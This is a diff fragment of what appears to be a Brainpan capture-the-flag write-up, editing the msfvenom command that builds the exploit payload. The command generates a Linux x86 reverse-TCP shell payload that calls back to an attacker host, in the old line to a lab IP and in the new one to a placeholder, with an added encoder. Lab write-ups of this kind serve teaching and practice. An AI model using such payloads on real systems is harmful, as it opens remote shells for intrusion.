@@ -456,7 +456,7 @@ The payload consists of:
 ### Generating the BrainpanCTF Payload
 
 ```bash
-msfvenom -p linux/x86/shell_reverse_tcp LPORT=443 LHOST=10.11.23.211 -f py -v shellcode -a x86 –platform Linux -b "\x00"
+msfvenom -p linux/x86/shell_reverse_tcp LHOST=<kali-ip> LPORT=443  -v shellcode -a x86 –platform Linux -b "\x00" -e x86/shikata_ga_nai -f py
 ```
 
 ### Exploit Script
